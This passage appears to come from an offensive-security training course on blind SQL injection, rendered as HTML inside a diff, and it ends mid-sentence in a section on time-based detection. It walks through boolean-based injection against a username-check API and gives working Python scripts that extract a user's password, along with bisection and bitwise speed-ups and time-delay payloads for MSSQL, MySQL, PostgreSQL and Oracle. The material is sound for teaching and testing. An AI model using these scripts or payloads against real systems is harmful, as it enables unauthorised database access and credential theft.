+                usernameHelp.<span class="hljs-property">innerHTML</span> = <span class="hljs-string">"&lt;span style='color:green'&gt;The username '"</span> + username + <span class="hljs-string">"' is &lt;b&gt;available&lt;/b&gt;&lt;/span&gt;"</span>;
+            } <span class="hljs-keyword">else</span> {
+                usernameHelp.<span class="hljs-property">innerHTML</span> = <span class="hljs-string">"&lt;span style='color:red'&gt;The username '"</span> + username + <span class="hljs-string">"' is &lt;b&gt;taken&lt;/b&gt;, please use a different one&lt;/span&gt;"</span>;
+            }
+        }
+    };
+    xhr.<span class="hljs-title function_">open</span>(<span class="hljs-string">"GET"</span>, <span class="hljs-string">"/api/check-username.php?u="</span> + <span class="hljs-variable language_">document</span>.<span class="hljs-title function_">getElementById</span>(<span class="hljs-string">"usernameInput"</span>).<span class="hljs-property">value</span>, <span class="hljs-literal">true</span>);
+    xhr.<span class="hljs-title function_">send</span>();
+}
+</code></pre></div><p>What it does is:</p>
+<ol>
+<li>Sends a GET request to <code>/api/check-username.php?u=&lt;username&gt;</code></li>
+<li>Updates the <code>usernameHelp</code> element to inform the user if the given username is available or taken, depending on the response from <code>/api/check-username.php</code>.</li>
+</ol>
+<p>Using <a href="https://portswigger.net/burp" target="_blank" rel="noopener noreferrer">BurpSuite</a> we can try a few various usernames out. For example <code>admin</code> and <code>maria</code> both return <code>status: taken</code>. More interesting, however, is that when we supply a single quote as the username the server returns an <code>Error 500: Internal Server Error</code>.</p>
+<p><img class="md-image" src="../../assets/media/5c/5c937f2fe3b79040.webp" alt="Network tool showing HTTP GET request to check username and response with 500 Internal Server Error." width="964" height="285" loading="lazy" decoding="async" data-full="../../assets/media/5c/5c937f2fe3b79040.webp" data-caption="Network tool showing HTTP GET request to check username and response with 500 Internal Server Error."></p>
+<h2 id="section-3-h2-3" class="anchored">Confirming the SQL Injection Vulnerability</h2>
+<p>This suggests the presence of an <code>SQL injection</code> vulnerability. The query that is evaluated on the back-end most likely looks something like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> Username <span class="hljs-keyword">FROM</span> Users <span class="hljs-keyword">WHERE</span> Username <span class="hljs-operator">=</span> <span class="hljs-string">'&lt;u&gt;'</span>
+</code></pre></div><p>By this logic, injecting <code>' or '1'='1</code> should make the query return something and in turn make the server think this 'username' is already taken. We can confirm this theory by sending the following request in Burp:</p>
+<p><img class="md-image" src="../../assets/media/eb/eb3c95a4264d9145.webp" alt="Network tool showing HTTP GET request to check username with encoded input and response indicating status 'taken'." width="934" height="285" loading="lazy" decoding="async" data-full="../../assets/media/eb/eb3c95a4264d9145.webp" data-caption="Network tool showing HTTP GET request to check username with encoded input and response indicating status 'taken'."></p>
+<p>In this case, we have found a <code>boolean-based SQL injection</code>. We can inject whatever we want, but the server will only respond with <code>status:taken</code> or <code>status:available</code> meaning we will have to rely on using "Yes/No" questions to infer the data we want to extract from the database.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Designing the Oracle<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-4-h2-1" class="anchored">Theory</h2>
+<p>We want to write a script that will exploit the <code>blind SQLi</code> we found to dump the password of a target user. Our first step is to design an <code>oracle</code> that we can send queries to and receive either <code>true</code> or <code>false</code>.</p>
+<p>Let's say we want to evaluate a basic query (<code>q</code>). Since we know the username <code>maria</code> exists in the system, we can add <code>' AND q-- -</code> to see if our target query evaluates as <code>true</code> or <code>false</code>. This works because we know the server should result <code>status:taken</code> for <code>maria</code> and so if it remains <code>status:taken</code> then it means <code>q</code> is evaluated as <code>true</code>, and if it returns <code>status:available</code> then it means <code>q</code> evaluated as <code>false</code>.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> Username <span class="hljs-keyword">FROM</span> Users <span class="hljs-keyword">WHERE</span> Username <span class="hljs-operator">=</span> <span class="hljs-string">'maria'</span> <span class="hljs-keyword">AND</span> q<span class="hljs-comment">-- -'</span>
+</code></pre></div><p>For example, to test the query <code>1=1</code> we can inject <code>maria' AND 1=1-- -</code> and receive the result <code>status:taken</code> which indicates the server evaluated it as <code>true</code>.</p>
+<p><img class="md-image" src="../../assets/media/05/057b078e1a157c5c.webp" alt="Network tool showing HTTP GET request to check username with SQL injection attempt and response indicating status 'taken'." width="953" height="296" loading="lazy" decoding="async" data-full="../../assets/media/05/057b078e1a157c5c.webp" data-caption="Network tool showing HTTP GET request to check username with SQL injection attempt and response indicating status 'taken'."></p>
+<p>Likewise, we can test the query <code>1=0</code> by injecting <code>maria' AND 1=0-- -</code> and receive the response <code>status:available</code> indicating the server evaluated it as <code>false</code>.</p>
+<p><img class="md-image" src="../../assets/media/40/4029c4c8a7b9d3a7.webp" alt="Network tool showing HTTP GET request to check username with SQL injection attempt and response indicating status 'available'." width="947" height="288" loading="lazy" decoding="async" data-full="../../assets/media/40/4029c4c8a7b9d3a7.webp" data-caption="Network tool showing HTTP GET request to check username with SQL injection attempt and response indicating status 'available'."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> We must use a username that is already taken, like <code>maria</code> for this web app or any other user we register. This is so a query that returns true would give us <code>taken</code>. Otherwise, if we use a username that is not taken, then the output of any query would be <code>available</code>, whether it's true or false.</p>
+    </div>
+</div>
+<h2 id="section-4-h2-2" class="anchored">Practice</h2>
+<p>In Python, we can script this as follows. The function <code>oracle(q)</code> URL-encodes our payload (<code>maria' AND (q)-- -</code>), and then sends it in a GET request to <code>api/check-username.php</code>. Upon receiving the response, it checks if the value of <code>status</code> is <code>taken</code> or <code>available</code>, indicating <code>true</code> or <code>false</code> query evaluations respectively.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment">#!/usr/bin/python3</span>
+
+<span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">import</span> json
+<span class="hljs-keyword">import</span> sys
+<span class="hljs-keyword">from</span> urllib.parse <span class="hljs-keyword">import</span> quote_plus
+
+<span class="hljs-comment"># The user we are targeting</span>
+target = <span class="hljs-string">"maria"</span>
+
+<span class="hljs-comment"># Checks if query `q` evaluates as `true` or `false`</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">oracle</span>(<span class="hljs-params">q</span>):
+    p = quote_plus(<span class="hljs-string">f"<span class="hljs-subst">{target}</span>' AND (<span class="hljs-subst">{q}</span>)-- -"</span>)
+    r = requests.<span class="hljs-title function_ invoke__">get</span>(
+        <span class="hljs-string">f"http://192.168.43.37/api/check-username.php?u=<span class="hljs-subst">{p}</span>"</span>
+    )
+    j = json.<span class="hljs-title function_ invoke__">loads</span>(r.<span class="hljs-property">text</span>)
+    <span class="hljs-keyword">return</span> j[<span class="hljs-string">'status'</span>] == <span class="hljs-string">'taken'</span>
+
+<span class="hljs-comment"># Check if oracle evalutes `1=1` and `1=0` as expected</span>
+<span class="hljs-keyword">assert</span> oracle(<span class="hljs-string">"1=1"</span>)
+<span class="hljs-keyword">assert</span> <span class="hljs-keyword">not</span> oracle(<span class="hljs-string">"1=0"</span>)
+</code></pre></div><h2 id="section-4-h2-3" class="anchored">Question</h2>
+<p>Use the oracle to figure out the number of rows in the <code>user</code> table. You can use the query below as a base:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">(<span class="hljs-keyword">select</span> <span class="hljs-built_in">count</span>(<span class="hljs-operator">*</span>) <span class="hljs-keyword">from</span> users) <span class="hljs-operator">&gt;</span> <span class="hljs-number">0</span>
+</code></pre></div></div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Extracting Data<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-5-h2-1" class="anchored">Finding the Length</h2>
+<p>Now that we have a functioning oracle, we can get to work on dumping passwords! The first thing we have to do is find the length of the password. We can do this by using <a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/len-transact-sql?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">LEN(string)</a>, starting from <code>1</code> and going up until we get a positive result.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Get the target's password length</span>
+length = <span class="hljs-number">0</span>
+<span class="hljs-comment"># Loop until the value of `length` matches `LEN(password)`</span>
+<span class="hljs-keyword">while</span> <span class="hljs-keyword">not</span> oracle(<span class="hljs-string">f"LEN(password)=<span class="hljs-subst">{length}</span>"</span>):
+    length += <span class="hljs-number">1</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">f"[*] Password length = <span class="hljs-subst">{length}</span>"</span>)
+</code></pre></div><p>If we run the script at this point we should get the length of <code>maria's</code> password after a couple of seconds:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python poc.py
+[*] Password length = &lt;SNIP&gt;
+</code></pre></div><h2 id="section-5-h2-2" class="anchored">Dumping the Characters</h2>
+<p>Knowing the length of the password we want to dump, we can start dumping one character at a time. In SQL, we can get a single character from a column with  <a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/substring-transact-sql?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">SUBSTRING(expression, start, length)</a>. In this case we are interested in the <code>N-th</code> character of the <code>password</code>, so we'd use <code>SUBSTRING(password, N, 1)</code>.</p>
+<p>Next, to make things a bit simpler, we can convert this character into a decimal value using <a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/ascii-transact-sql?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">ASCII(character)</a>. ASCII characters have decimal values from <a href="https://www.asciitable.com/" target="_blank" rel="noopener noreferrer">0 to 127</a>, so we can simply ask the server if <code>ASCII(SUBSTRING(password, N, 1))=C</code> for values of <code>C</code> in <code>[0,127]</code>.</p>
+<p>First, let's try to manually dump the first character, to further understand how this attack works. Let's start with the first character at position 1 (<code>SUBSTRING(password, 1, 1)</code>), and try the first character in the <a href="https://www.asciitable.com/" target="_blank" rel="noopener noreferrer">ASCII table</a> with value <code>0</code>. This would make the following SQL query:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">maria<span class="hljs-string">' AND ASCII(SUBSTRING(password,1,1))=0-- -
+</span></code></pre></div><p>Now, if we send a query with the above injection, we get <code>available</code>, meaning the first character is not ASCII character <code>0</code>:
+<img class="md-image" src="../../assets/media/60/601b2b030a8cda99.webp" alt="Network tool showing HTTP GET request with SQL injection attempt using ASCII function and response indicating status 'available'." width="1600" height="466" loading="lazy" decoding="async" data-full="../../assets/media/60/601b2b030a8cda99.webp" data-caption="Network tool showing HTTP GET request with SQL injection attempt using ASCII function and response indicating status 'available'."></p>
+<p>This is expected since the first ASCII character is a <code>null</code> character. This is why it may make more sense to limit our search to printable ASCII characters, which range from 32 to 126. For the sake of demonstrating a valid match, we will assume the first character of the password to be the number <code>9</code>, or <code>57</code> in the <a href="https://www.asciitable.com/" target="_blank" rel="noopener noreferrer">ASCII table</a>. This time, when we send the query we get <code>taken</code>, meaning we got a valid match and that the <code>1st</code> character in the <code>password</code> field is <code>57</code> in ASCII or the character <code>9</code>:
+<img class="md-image" src="../../assets/media/22/22319fdfcf111715.webp" alt="Network tool showing HTTP GET request with SQL injection attempt using ASCII function and response indicating status 'taken'." width="1600" height="468" loading="lazy" decoding="async" data-full="../../assets/media/22/22319fdfcf111715.webp" data-caption="Network tool showing HTTP GET request with SQL injection attempt using ASCII function and response indicating status 'taken'."></p>
+<h2 id="section-5-h2-3" class="anchored">Automating it</h2>
+<p>In our Python script, it should look like this:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump the target's password</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"[*] Password = "</span>, end=<span class="hljs-string">''</span>)
+<span class="hljs-comment"># Loop through all character indices in the password. SQL starts with 1, not 0</span>
+<span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">1</span>, length + <span class="hljs-number">1</span>):
+   <span class="hljs-comment"># Loop through all decimal values for printable ASCII characters (0x20-0x7E)</span>
+   <span class="hljs-keyword">for</span> c <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">32</span>,<span class="hljs-number">127</span>):
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">f"ASCII(SUBSTRING(password,<span class="hljs-subst">{i}</span>,1))=<span class="hljs-subst">{c}</span>"</span>):
+            <span class="hljs-built_in">print</span>(<span class="hljs-built_in">chr</span>(c), end=<span class="hljs-string">''</span>)
+            sys.<span class="hljs-property">stdout</span>.<span class="hljs-title function_ invoke__">flush</span>()
+<span class="hljs-built_in">print</span>()
+</code></pre></div><p>Running our script we should now get both the password length and the complete password. This will take quite a long time though; you can either wait it out or check out the <code>Optimizing</code> section and come back here.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python poc.py
+[*] Password length = &lt;SNIP&gt;
+[*] Password = &lt;SNIP&gt;
+</code></pre></div></div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Optimizing<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-6-h2-1" class="anchored">The Need for Speed</h2>
+<p>Although the script we've written works, it is inefficient and slow. In total, the script sends <code>4128</code> requests and takes <code>1005.671</code> seconds. In this section, we will introduce two algorithms that we can use to drastically improve these numbers.</p>
+<h2 id="section-6-h2-2" class="anchored">Bisection</h2>
+<p>The <code>bisection</code> blind SQL injection algorithm works by repeatedly splitting the search area in half until we have only one option left. In this case, the search area is all possible ASCII values, so <code>0-127</code>. Let's imagine we are trying to dump the <code>1st character of password</code> which is the character <code>'-'</code> whose ASCII value is equal to <code>45</code>.</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">Target = <span class="hljs-string">'-'</span> = 45
+</code></pre></div><p>We set the <code>lower</code> and <code>upper boundaries</code> of the search area to <code>0</code> and <code>127</code> respectively and calculate the midpoint (rounding down if necessary). Next, we use our SQL injection to evaluate the query <code>ASCII(SUBSTRING(password,1,1)) BETWEEN &lt;LBound&gt; AND &lt;Midpoint&gt;</code>. We are simply asking the server whether our character lies <code>within this range</code>, and if it does we can <code>exclude all outside characters</code> and keep <code>reducing the range</code> until we locate our character's position.</p>
+<p>These are the seven requests that we will end up sending to dump the target character:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">LBound = 0, UBound = 127
+-&gt; Midpoint = (0+127)//2 = 63
+-&gt; Is &lt;target&gt; between 0 and 63? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 0 AND 63
+-&gt; Yes: UBound = 63 - 1 = 62
+
+LBound = 0, UBound = 62
+-&gt; Midpoint = (0+62)//2 = 31
+-&gt; Is &lt;target&gt; between 0 and 31? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 0 AND 31
+-&gt; No: LBound = 31 + 1 = 32
+
+LBound = 32, UBound = 62
+-&gt; Midpoint = (32+62)//2 = 47
+-&gt; Is &lt;target&gt; between 32 and 47? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 32 AND 47
+-&gt; Yes: UBound = 47 - 1 = 46
+
+LBound = 32, UBound = 46
+-&gt; Midpoint = (32+46)//2 = 39
+-&gt; Is &lt;target&gt; between 32 and 39? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 32 AND 39
+-&gt; No: LBound = 39 + 1 = 40
+
+LBound = 40, UBound = 46
+-&gt; Midpoint = (40+46)//2 = 43
+-&gt; Is &lt;target&gt; between 40 and 43? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 40 AND 43
+-&gt; No: LBound = 43 + 1 = 44
+
+LBound = 44, UBound = 46
+-&gt; Midpoint = (44+46)//2 = 45
+-&gt; Is &lt;target&gt; between 44 and 45? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 44 AND 45
+-&gt; Yes: UBound = 45 - 1 = 44
+
+LBound = 44, UBound = 45
+-&gt; Midpoint = (44+45)//2 = 44
+-&gt; Is &lt;target&gt; between 44 and 44? -&gt; ASCII(SUBSTRING(password,1,1)) BETWEEN 44 AND 44
+-&gt; No: LBound = 44 + 1 = 45
+
+LBound = 45 = Target
+</code></pre></div><p>We can see that the target value is now stored in <code>LBound</code>, and it only took <code>7</code> requests instead of the <code>45</code> that it would've taken the script we wrote last section.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> You may also set the lower bound to 32 to limit the characters to printable ASCII ones, like we did in the previous section.</p>
+    </div>
+</div>
+<p>Implementing this algorithm in our script is not very hard. Just make sure to comment out the previous loop first.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump the target's password</span>
+<span class="hljs-comment"># ...</span>
+
+<span class="hljs-comment"># Dump the target's password (Bisection)</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"[*] Password = "</span>, end=<span class="hljs-string">''</span>)
+<span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">1</span>, length + <span class="hljs-number">1</span>):
+    low = <span class="hljs-number">0</span>
+    high = <span class="hljs-number">127</span>
+    <span class="hljs-keyword">while</span> low &lt;= high:
+        mid = (low + high) // <span class="hljs-number">2</span>
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">f"ASCII(SUBSTRING(password,<span class="hljs-subst">{i}</span>,1)) BETWEEN <span class="hljs-subst">{low}</span> AND <span class="hljs-subst">{mid}</span>"</span>):
+            high = mid -<span class="hljs-number">1</span>
+        <span class="hljs-keyword">else</span>:
+            low = mid + <span class="hljs-number">1</span>
+    <span class="hljs-built_in">print</span>(<span class="hljs-built_in">chr</span>(low), end=<span class="hljs-string">''</span>)
+    sys.<span class="hljs-property">stdout</span>.<span class="hljs-title function_ invoke__">flush</span>()
+<span class="hljs-built_in">print</span>()
+</code></pre></div><p>In total, the bisection algorithm requires <code>256</code> requests and <code>61.556</code> seconds to dump <code>maria's</code> password. This is a great improvement.</p>
+<h2 id="section-6-h2-3" class="anchored">SQL-Anding</h2>
+<p><code>SQL-Anding</code> is another algorithm we can use to reduce the number of requests necessary. It involves thinking a little bit in binary. ASCII characters have values <code>0-127</code>, which in binary are <code>00000000-01111111</code>. Since the <code>most significant bit</code> is always a <code>0</code>, we only need to dump <code>7</code> of these bits. We can dump bits by having the server evaluate bitwise-and queries which are <code>true</code> if the targeted bit is a <code>1</code>, and <code>false</code> if the bit is a <code>0</code>.</p>
+<p>For example, the number <code>23</code> in binary is <code>00010111</code>, therefore <code>23 &amp; 4</code> is <code>4</code> and <code>23 &amp; 8</code> is <code>0</code>. We can set up a query like <code>ASCII(SUBSTRING(password,N,1)) &amp; X) &gt; 0</code> to test if the <code>N'th</code> character of <code>password</code> bitwise-and <code>X</code> is bigger than 0 or not to see if the bit which corresponds to <code>2^X</code> is a <code>1</code> or <code>0</code>.</p>
+<p>An example of using this technique to dump the character <code>9</code> looks like this:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">Target = <span class="hljs-string">'9'</span> = 57
+
+Is &lt;target&gt; bitwise-and 1 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 1) &gt; 0
+-&gt; Yes
+-&gt; Dump = ......1
+
+Is &lt;target&gt; bitwise-and 2 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 2) &gt; 0
+-&gt; No
+-&gt; Dump = .....01
+
+Is &lt;target&gt; bitwise-and 4 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 4) &gt; 0
+-&gt; No
+-&gt; Dump = ....001
+
+Is &lt;target&gt; bitwise-and 8 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 8) &gt; 0
+-&gt; Yes
+-&gt; Dump = ...1001
+
+Is &lt;target&gt; bitwise-and 16 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 16) &gt; 0
+-&gt; Yes
+-&gt; Dump = ..11001
+
+Is &lt;target&gt; bitwise-and 32 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 32) &gt; 0
+-&gt; Yes
+-&gt; Dump = .111001
+
+Is &lt;target&gt; bitwise-and 64 bigger than 0?
+-&gt; (ASCII(SUBSTRING(password,2,1)) &amp; 64) &gt; 0
+-&gt; No
+-&gt; Dump = 0111001
+
+Dump = 0111001 = 57 = <span class="hljs-string">'9'</span>
+</code></pre></div><p>We can implement this algorithm in our Python script like this. Once again, don't forget to comment out the previous loops.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump the target's password</span>
+<span class="hljs-comment"># ...</span>
+
+<span class="hljs-comment"># Dump the target's password (Bisection)</span>
+<span class="hljs-comment"># ...</span>
+
+<span class="hljs-comment"># Dump the target's password (SQL-Anding)</span>
+<span class="hljs-built_in">print</span>(<span class="hljs-string">"[*] Password = "</span>, end=<span class="hljs-string">''</span>)
+<span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">1</span>, length + <span class="hljs-number">1</span>):
+    c = <span class="hljs-number">0</span>
+    <span class="hljs-keyword">for</span> p <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">7</span>):
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">f"ASCII(SUBSTRING(password,<span class="hljs-subst">{i}</span>,1))&amp;<span class="hljs-subst">{<span class="hljs-number">2</span>**p}</span>&gt;0"</span>):
+            c |= <span class="hljs-number">2</span>**p
+    <span class="hljs-built_in">print</span>(<span class="hljs-built_in">chr</span>(c), end=<span class="hljs-string">''</span>)
+    sys.<span class="hljs-property">stdout</span>.<span class="hljs-title function_ invoke__">flush</span>()
+<span class="hljs-built_in">print</span>()
+</code></pre></div><p>This algorithm, like the <code>bisection</code> algorithm takes <code>256</code> requests, but runs ever so slightly faster at <code>60.281</code> seconds due to the query using instructions that run quicker.</p>
+<h2 id="section-6-h2-4" class="anchored">Further Optimization</h2>
+<p>Although these algorithms are already a massive improvement, this is only the beginning. We can further improve them with multithreading.</p>
+<p>In the case of <code>bisection</code>, the <code>7</code> requests we send to dump a character all depend on each other, so they must be sent in order, however individual characters are independent and can therefore be dumped in independent threads.</p>
+<p>When it comes to <code>SQL-Anding</code>, the <code>7</code> requests to dump a character are all independent of each other, and all characters are independent of each other, so we can have all the requests we need to send run parallel.</p>
+<p>If you're interested in learning more about this topic, then you can check out <a href="https://www.youtube.com/watch?v=zRBFpCvx1uM" target="_blank" rel="noopener noreferrer">this</a> video.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Identifying Time-based SQLi<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-7-h2-1" class="anchored">Scenario</h2>
+<p><code>Digcraft Hosting</code> want us to conduct a security assessment of their main website.</p>
+<p><img class="md-image" src="../../assets/media/61/61b575e39f798c49.webp" alt="Digcraft Hosting page with pricing plans: Silver $5/month for 1-5 people, Gold $25/month for 5-25 people, Diamond $45/month for 25+ people, all with free setup." width="1207" height="804" loading="lazy" decoding="async" data-full="../../assets/media/61/61b575e39f798c49.webp" data-caption="Digcraft Hosting page with pricing plans: Silver $5/month for 1-5 people, Gold $25/month for 5-25 people, Diamond $45/month for 25+ people, all with free setup."></p>
+<h2 id="section-7-h2-2" class="anchored">Playing with Headers</h2>
+<p>Looking at the website there don't seem to be any sources for user input, however, we shouldn't forget to test the <code>HTTP headers</code>! If there are any custom headers we should look at them first since they are surely used by the server, and next we can try common ones such as <code>Host</code>, <code>User-Agent</code>, and <code>X-Forwarded-For</code> which may be used.</p>
+<p>In this case, we want to look specifically for <code>time-based MSSQL injections</code>. To do this we can use the following payload in the header values:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';WAITFOR DELAY '</span><span class="hljs-number">0</span>:<span class="hljs-number">0</span>:<span class="hljs-number">10</span><span class="hljs-string">'--
+</span></code></pre></div><p><a href="https://learn.microsoft.com/en-us/sql/t-sql/language-elements/waitfor-transact-sql?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">WAITFOR</a> is a keyword which <code>blocks</code> the SQL query until a specific time; here we specify a delay of <code>10 seconds</code>.</p>
+<p>After playing around with the request headers we eventually identify a <code>time-based SQL injection</code> in the <code>User-Agent</code> header.</p>
+<p><img class="md-image" src="../../assets/media/88/884fd9d9b9e2d454.webp" alt="Network tool showing HTTP GET request with User-Agent and host details, and HTML response. Response time: 10.013 milliseconds." width="1052" height="500" loading="lazy" decoding="async" data-full="../../assets/media/88/884fd9d9b9e2d454.webp" data-caption="Network tool showing HTTP GET request with User-Agent and host details, and HTML response. Response time: 10.013 milliseconds."></p>
+<p>We can be fairly certain it's the payload we injected causing the 10-second wait by sending another query and verifying that the result comes back quicker.</p>
+<p><img class="md-image" src="../../assets/media/e7/e76656c2608b3306.webp" alt="Network tool showing HTTP GET request with User-Agent and host details, and HTML response. Response time: 9 milliseconds." width="1053" height="504" loading="lazy" decoding="async" data-full="../../assets/media/e7/e76656c2608b3306.webp" data-caption="Network tool showing HTTP GET request with User-Agent and host details, and HTML response. Response time: 9 milliseconds."></p>
+<h2 id="section-7-h2-3" class="anchored">Payloads</h2>
+<p>Time-based injections are of course not specific to MSSQL, but the syntax does differ a little bit for each language, so here are some example payloads we can use for other DBMSs:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Database</th>
+<th>Payload</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>MSSQL</td>
+<td><code>WAITFOR DELAY '0:0:10'</code></td>
+</tr>
+<tr>
+<td>MySQL/MariaDB</td>
+<td><code>AND (SELECT SLEEP(10) FROM dual WHERE database() LIKE '%')</code></td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td><code>|| (SELECT 1 FROM PG_SLEEP(10))</code></td>
+</tr>
+<tr>
+<td>Oracle</td>
+<td><code>AND 1234=DBMS_PIPE.RECEIVE_MESSAGE('RaNdStR',10)</code></td>
+</tr>
+</tbody>
+</table></div></div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Oracle Design<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-8-h2-1" class="anchored">Theory</h2>
+<p>In this case, no results or SQL error messages are displayed from the injection in the <code>User-Agent</code> header. All we know is that the query <code>does not run synchronously</code> because the rest of the page waits for it to complete before being returned to us. To extract data in this situation, we can make the server evaluate queries and then wait for different amounts of time based on the outcome, so for example let's imagine we want to know if the query <code>q</code> is <code>true</code> or <code>false</code>. We can set the User-Agent so that a query similar to the following is executed. If <code>q</code> is <code>true</code>, then the server will wait <code>5 seconds</code> before responding, and if <code>q</code> is <code>false</code> the server will respond immediately.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> ... <span class="hljs-keyword">FROM</span> ... <span class="hljs-keyword">WHERE</span> ... <span class="hljs-operator">=</span> <span class="hljs-string">'Mozilla Firefox...'</span>; IF (q) WAITFOR DELAY <span class="hljs-string">'0:0:5'</span><span class="hljs-comment">--'</span>
+</code></pre></div><p>For example, let's once again test the <code>1=0</code> and <code>1=1</code> queries. First, testing a <code>False</code> query (e.g. <code>1=0</code>) does not result in any delay, and we get an instant response, as shown below:
+<img class="md-image" src="../../assets/media/ce/ced4f7e3d1038093.webp" alt="Network tool showing HTTP GET request with User-Agent including SQL injection attempt and response with status 200 OK." width="1600" height="495" loading="lazy" decoding="async" data-full="../../assets/media/ce/ced4f7e3d1038093.webp" data-caption="Network tool showing HTTP GET request with User-Agent including SQL injection attempt and response with status 200 OK."></p>
+<p>Now, if we test a query that results in <code>True</code> (e.g. <code>1=1</code>), we do get a delayed response by the the time we specified, as shown below:
